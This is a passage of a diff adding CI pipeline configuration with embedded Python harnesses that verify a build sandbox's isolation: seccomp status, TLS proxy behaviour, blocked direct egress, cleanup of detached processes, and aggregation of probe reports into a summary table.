+                  raise AssertionError('direct external connection succeeded: ' + host)
+      print(json.dumps(results))
+      '''
+
+      def direct_egress():
+          r = py_child(DIRECT_EGRESS_CLIENT)
+          data = json.loads(r.stdout)
+          assert len(data) == 2 and all(not item['connected'] for item in data), data
+          return data
+
+      DETACHED_CLIENT = r'''
+      import json, os, subprocess, sys
+      p = subprocess.Popen(['sleep', '30'], start_new_session=True,
+                           stdin=subprocess.DEVNULL, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+      print(json.dumps({'pid': p.pid, 'sid': os.getsid(p.pid)}), flush=True)
+      if len(sys.argv) > 1:
+          import time
+          time.sleep(30)
+      '''
+
+      def detached_cleanup():
+          r = py_child(DETACHED_CLIENT)
+          data = json.loads(r.stdout)
+          assert data['pid'] == data['sid'], data
+          assert data['pid'] in user_processes(), 'detached child was not found in /proc'
+          killed = sweep()
+          assert data['pid'] in killed, killed
+          assert not user_processes(), user_processes()
+          return {'detached_pid': data['pid'], 'killed': killed, 'remaining': []}
+
+      def timeout_cleanup():
+          timed_out = False
+          try:
+              py_child(DETACHED_CLIENT, 'wait', timeout=1)
+          except RuntimeError as exc:
+              if not isinstance(exc.__cause__, subprocess.TimeoutExpired):
+                  raise
+              timed_out = True
+          finally:
+              killed = sweep()
+          assert timed_out, 'long-running child did not time out'
+          assert killed, 'detached child of timed-out process was not cleaned up'
+          assert not user_processes(), user_processes()
+          return {'timed_out': True, 'killed': killed, 'remaining': []}
+
+      def cleanup():
+          errors = []
+          killed = []
+          if 'child' in ctx:
+              try:
+                  killed = sweep()
+              except BaseException:
+                  errors.append(traceback.format_exc())
+          server = ctx.pop('server', None)
+          if server is not None:
+              try:
+                  if 'server_thread' in ctx:
+                      server.shutdown()
+                  server.server_close()
+                  wait_proxy()
+              except BaseException:
+                  errors.append(traceback.format_exc())
+          for key in ('monitor', 'child'):
+              if key in ctx:
+                  try:
+                      shutil.rmtree(ctx[key])
+                  except BaseException:
+                      errors.append(traceback.format_exc())
+          if errors:
+              raise RuntimeError('\n'.join(errors))
+          unexpected = [e for e in events if e['kind'] == 'PROXY_ERROR']
+          assert not unexpected, unexpected
+          return {'killed_leftovers': killed}
+
+      def main():
+          try:
+              test('plan_artifact', load_plan)
+              test('kernel_and_seccomp', kernel_and_seccomp)
+              test('setup', setup)
+              test('monitor_isolation', isolation)
+              test('resource_limits_and_no_new_privs', resource_limits)
+              test('node_nonroot_startup', node_startup)
+              test('strace_root', strace_root)
+              test('strace_unprivileged', strace_unprivileged)
+              test('strace_root_monitor_unprivileged', strace_root_monitor)
+              test('inotify_canary', inotify_canary)
+              test('tls_certificates', certificates)
+              test('proxy_start', start_proxy)
+              for runtime in ('python', 'node'):
+                  test(runtime + '_http', lambda runtime=runtime: proxy_case(runtime, False))
+                  test(runtime + '_https', lambda runtime=runtime: proxy_case(runtime, True))
+                  for mode in ('untrusted_ca', 'wrong_hostname'):
+                      test(runtime + '_https_' + mode,
+                           lambda runtime=runtime, mode=mode: proxy_case(runtime, True, mode))
+              test('node_fetch_http', lambda: proxy_case('node_fetch', False))
+              test('node_fetch_https', lambda: proxy_case('node_fetch', True))
+              test('baseline_connect_refusal', baseline_connect)
+              test('direct_egress_containment', direct_egress)
+              test('detached_process_cleanup', detached_cleanup)
+              test('timeout_cleanup', timeout_cleanup)
+          finally:
+              test('cleanup', cleanup)
+
+
+      exit_code = 1
+      try:
+          save()
+          main()
+          missing = sorted(set(REQUIRED_TESTS) - set(report['tests']))
+          assert not missing, 'required tests did not run: ' + repr(missing)
+          failed = [name for name, item in report['tests'].items() if item.get('status') != 'PASS']
+          if failed:
+              print('FAIL ' + stage + ': ' + ', '.join(failed), file=sys.stderr, flush=True)
+          else:
+              report['status'] = 'PASS'
+              exit_code = 0
+      except BaseException:
+          record_error('harness')
+          report['status'] = 'FAIL'
+          exit_code = 1
+
+      try:
+          report['wall_ms'] = int((time.monotonic() - t0) * 1000)
+          if stage == 'probe-plan':
+              report.pop('plan_sha256', None)
+              report['plan_sha256'] = plan_digest(report)
+          save()
+          print('PROBE_REPORT ' + stage + ' ' + json.dumps(report, sort_keys=True), flush=True)
+      except BaseException:
+          traceback.print_exc()
+          exit_code = 1
+
+      sys.exit(exit_code)
+      PY
+  probe-verify:
+    description: 'Probe Stage 3: Aggregates all 4-VM probe results into ::sandbox-summary:: and tests annotations'
+    needs:
+    - probe-plan
+    - probe-base
+    - probe-head
+    inputs:
+    - path: .probe-in-plan
+      from:
+        check: probe-plan
+        output: plan
+    - path: .probe-in-base
+      from:
+        check: probe-base
+        output: trace
+    - path: .probe-in-head
+      from:
+        check: probe-head
+        output: trace
+    shell: bash
+    timeout: 2m
+    script: |
+      set -euo pipefail
+      export TMPDIR=/var/tmp
+      PROBE_REPORT=.probe-verify/verify.json
+      probe_exit() {
+        local rc=$?
+        trap - EXIT
+        if [ "$rc" -ne 0 ]; then
+          echo "FAIL: probe-verify exited with status $rc" >&2
+          python3 -I - "$PROBE_REPORT" probe-verify "$rc" <<'FALLBACK' || echo "FAIL: could not write fallback report" >&2
+      import json, os, sys, traceback
+      path, stage, code = sys.argv[1], sys.argv[2], int(sys.argv[3])
+      try:
+          data = None
+          if os.path.isfile(path):
+              with open(path, encoding='utf-8') as f:
+                  data = json.load(f)
+          if not isinstance(data, dict):
+              data = {'probe_version': 2, 'stage': stage, 'tests': {}}
+          if data.get('status') != 'FAIL' or not any(
+              item.get('status') == 'FAIL' for item in data.get('tests', {}).values()
+          ):
+              data.setdefault('tests', {})['harness'] = {
+                  'status': 'FAIL', 'traceback': f'Check exited with status {code} without a completed failure report.'}
+          data['status'] = 'FAIL'
+          os.makedirs(os.path.dirname(path), exist_ok=True)
+          with open(path, 'w', encoding='utf-8') as f:
+              json.dump(data, f, sort_keys=True, indent=2)
+              f.write('\n')
+      except BaseException:
+          traceback.print_exc()
+          sys.exit(1)
+      FALLBACK
+        fi
+        exit "$rc"
+      }
+      trap probe_exit EXIT
+      mkdir -p .probe-verify
+      rm -f "$PROBE_REPORT"
+      python3 -I - probe-verify "$PROBE_REPORT" <<'PY'
+      import ctypes, errno, hashlib, json, os, platform, pwd, re, secrets, select, shutil, signal
+      import socket, socketserver, ssl, struct, subprocess, sys, tempfile, threading, time, traceback
+
+      stage, out_path = sys.argv[1], sys.argv[2]
+      t0 = time.monotonic()
+      report = {'probe_version': 2, 'stage': stage, 'status': 'FAIL', 'arch': platform.machine(), 'tests': {}}
+
+      def save():
+          tmp = out_path + '.tmp'
+          with open(tmp, 'w', encoding='utf-8') as f:
+              json.dump(report, f, sort_keys=True, indent=2)
+              f.write('\n')
+          os.replace(tmp, out_path)
+
+      def record_error(name):
+          tb = traceback.format_exc()
+          report['tests'][name] = {'status': 'FAIL', 'traceback': tb}
+          report['status'] = 'FAIL'
+          print('FAIL ' + stage + '/' + name + '\n' + tb, file=sys.stderr, flush=True)
+
+      def test(name, fn):
+          start = time.monotonic()
+          try:
+              details = fn()
+              json.dumps(details)
+              report['tests'][name] = {'status': 'PASS', 'details': details}
+          except BaseException:
+              record_error(name)
+          report['tests'][name]['wall_ms'] = int((time.monotonic() - start) * 1000)
+          print(report['tests'][name]['status'] + ' ' + stage + '/' + name, flush=True)
+          save()
+          return report['tests'][name]['status'] == 'PASS'
+
+      def run(cmd, timeout=15, check=True, binary=False, **kw):
+          p = subprocess.Popen(cmd, stdin=subprocess.DEVNULL, stdout=subprocess.PIPE, stderr=subprocess.PIPE,
+                               text=not binary, start_new_session=True, close_fds=True, **kw)
+          try:
+              out, err = p.communicate(timeout=timeout)
+          except subprocess.TimeoutExpired as exc:
+              try:
+                  os.killpg(p.pid, signal.SIGKILL)
+              except ProcessLookupError:
+                  pass
+              out, err = p.communicate()
+              raise RuntimeError(f'Command timed out after {timeout}s: {cmd[:3]}\nstdout:\n{out}\nstderr:\n{err}') from exc
+          if check and p.returncode != 0:
+              raise RuntimeError(f'Command exited {p.returncode}: {cmd[:3]}\nstdout:\n{out}\nstderr:\n{err}')
+          return subprocess.CompletedProcess(cmd, p.returncode, out, err)
+
+      def status_fields(path='/proc/self/status'):
+          wanted = {'Uid', 'Gid', 'Groups', 'CapInh', 'CapPrm', 'CapEff', 'CapBnd', 'CapAmb',
+                    'NoNewPrivs', 'Seccomp', 'Seccomp_filters', 'TracerPid'}
+          with open(path, encoding='utf-8') as f:
+              result = {}
+              for line in f:
+                  key, sep, value = line.partition(':')
+                  if sep and key in wanted:
+                      result[key] = value.strip()
+          return result
+
+      def kernel_and_seccomp():
+          uname = run(['uname', '-a']).stdout.strip()
+          assert uname
+          with open('/proc/self/status', encoding='utf-8') as f:
+              lines = [line.rstrip('\n') for line in f if line.startswith(('Seccomp:', 'Seccomp_filters:'))]
+          print('kernel: ' + uname, flush=True)
+          for line in lines:
+              print(line, flush=True)
+          fields = status_fields()
+          assert 'Seccomp' in fields, 'Seccomp missing from /proc/self/status'
+          if 'Seccomp_filters' not in fields:
+              print('Seccomp_filters: not exposed by this kernel', flush=True)
+          return {'uname': uname, 'seccomp': fields['Seccomp'],
+                  'seccomp_filters': fields.get('Seccomp_filters'), 'status': fields}
+
+      def plan_digest(plan):
+          data = dict(plan)
+          data.pop('plan_sha256', None)
+          return hashlib.sha256(json.dumps(data, sort_keys=True, separators=(',', ':')).encode()).hexdigest()
+
+      def load_json(path):
+          with open(path, encoding='utf-8') as f:
+              return json.load(f)
+
+      def require_pass(data, expected_stage, required):
+          assert data.get('probe_version') == 2, (expected_stage, 'unexpected probe version')
+          assert data.get('stage') == expected_stage, (expected_stage, data.get('stage'))
+          assert data.get('status') == 'PASS', (expected_stage, 'report status', data.get('status'))
+          tests = data['tests']
+          missing = sorted(set(required) - set(tests))
+          assert not missing, (expected_stage, 'missing tests', missing)
+          failed = {name: item for name, item in tests.items() if item.get('status') != 'PASS'}
+          assert not failed, (expected_stage, 'failed tests', failed)
+
+      ctx = {}
+
+      def load_plan():
+          plan = load_json('.probe-in-plan/plan.json')
+          require_pass(plan, 'probe-plan', PLAN_TESTS)
+          digest = plan_digest(plan)
+          assert digest == plan.get('plan_sha256'), 'plan content hash mismatch'
+          ctx['plan'] = plan
+          report['plan_sha256'] = digest
+          return {'plan_sha256': digest}
+
+      PLAN_TESTS = ['runtime_versions', 'kernel_and_seccomp', 'wolfi_packages', 'git_base_revision']
+      SANDBOX_TESTS = ['plan_artifact', 'kernel_and_seccomp', 'setup', 'monitor_isolation', 'resource_limits_and_no_new_privs', 'node_nonroot_startup', 'strace_root', 'strace_unprivileged', 'strace_root_monitor_unprivileged', 'inotify_canary', 'tls_certificates', 'proxy_start', 'python_http', 'python_https', 'python_https_untrusted_ca', 'python_https_wrong_hostname', 'node_http', 'node_https', 'node_https_untrusted_ca', 'node_https_wrong_hostname', 'node_fetch_http', 'node_fetch_https', 'baseline_connect_refusal', 'direct_egress_containment', 'detached_process_cleanup', 'timeout_cleanup', 'cleanup']
+      REQUIRED_TESTS = ['plan_artifact', 'kernel_and_seccomp', 'base_artifact_and_tests', 'head_artifact_and_tests', 'emit_annotations']
+
+      def load_side(side):
+          path = '.probe-in-' + side + '/trace.json'
+          data = load_json(path)
+          ctx[side] = data
+          require_pass(data, 'probe-' + side, SANDBOX_TESTS)
+          assert data.get('plan_sha256') == report.get('plan_sha256') and report.get('plan_sha256'), side
+          assert not [e for e in data['proxy_events'] if e['kind'] == 'PROXY_ERROR'], side
+          with open(path, 'rb') as f:
+              digest = hashlib.sha256(f.read()).hexdigest()
+          return {'artifact_sha256': digest, 'tests': len(data['tests']), 'arch': data['arch']}
+
+      def annotations():
+          for level in ('error', 'warning', 'notice'):
+              print(f'::{level} file=.chainguard/ci.yaml,line=1::[PROBE ANNOTATION CHECK] '
+                    f'Verifying ::{level}:: rendering in Chainguard Checks.', flush=True)
+          return {'emitted': ['error', 'warning', 'notice']}
+
+      def main():
+          test('plan_artifact', load_plan)
+          test('kernel_and_seccomp', kernel_and_seccomp)
+          test('base_artifact_and_tests', lambda: load_side('base'))
+          test('head_artifact_and_tests', lambda: load_side('head'))
+          test('emit_annotations', annotations)
+
+          print('::sandbox-summary::')
+          print('## Chainguard Checks Live Probe Results')
+          print('')
+          print('| Stage | Test | Result |')
+          print('| --- | --- | --- |')
+          for label, data in [('probe-plan', ctx.get('plan')), ('probe-base', ctx.get('base')),
+                              ('probe-head', ctx.get('head')), ('probe-verify', report)]:
+              if data is None:
+                  print(f'| {label} | report | FAIL |')
+                  continue
+              for name, item in data.get('tests', {}).items():
+                  print(f"| {label} | {name} | {item.get('status', 'FAIL')} |")
+          print('')
+          for label, data in [('probe-plan', ctx.get('plan')), ('probe-base', ctx.get('base')),
+                              ('probe-head', ctx.get('head')), ('probe-verify', report)]:
+              if data:
+                  kernel = data.get('tests', {}).get('kernel_and_seccomp', {}).get('details')
+                  if kernel:
+                      print(f"- **{label}:** {kernel['uname']}; Seccomp={kernel['seccomp']}; "
+                            f"Seccomp_filters={kernel['seccomp_filters']}")
+          print('::end-sandbox-summary::')
+
+
+      exit_code = 1
+      try:
+          save()
+          main()
+          missing = sorted(set(REQUIRED_TESTS) - set(report['tests']))
+          assert not missing, 'required tests did not run: ' + repr(missing)
+          failed = [name for name, item in report['tests'].items() if item.get('status') != 'PASS']
+          if failed:
+              print('FAIL ' + stage + ': ' + ', '.join(failed), file=sys.stderr, flush=True)
+          else:
+              report['status'] = 'PASS'
+              exit_code = 0
+      except BaseException:
+          record_error('harness')
+          report['status'] = 'FAIL'
+          exit_code = 1
+
+      try:
+          report['wall_ms'] = int((time.monotonic() - t0) * 1000)
+          if stage == 'probe-plan':
+              report.pop('plan_sha256', None)
+              report['plan_sha256'] = plan_digest(report)
+          save()
+          print('PROBE_REPORT ' + stage + ' ' + json.dumps(report, sort_keys=True), flush=True)
+      except BaseException:
+          traceback.print_exc()
+          exit_code = 1
+
+      sys.exit(exit_code)
+      PY
